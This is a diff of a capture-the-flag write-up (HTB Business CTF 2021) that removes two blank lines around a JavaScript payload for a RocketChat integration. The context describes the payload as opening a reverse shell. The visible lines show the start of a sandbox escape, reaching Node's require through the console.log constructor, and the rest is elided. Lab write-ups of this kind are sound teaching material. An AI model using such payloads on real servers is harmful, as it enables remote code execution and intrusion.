@@ -84,7 +84,6 @@ We can obviously exploit this by putting in a script that creates a reverse shel
 
 We had to use JavaScript as this was the language used by RocketChat integrations, so here is our js payload:
 ```javascript
-
 class Script {
   process_incoming_request({ request }) {
     const require = console.log.constructor('return process.mainModule.require')();
@@ -108,7 +107,6 @@ class Script {
     }
   }
 }
-
 ```
 
 <img src="/assets/img/HTB_Business_CTF_2021/rocket_payload.png" alt="Payload" class="center-image" />
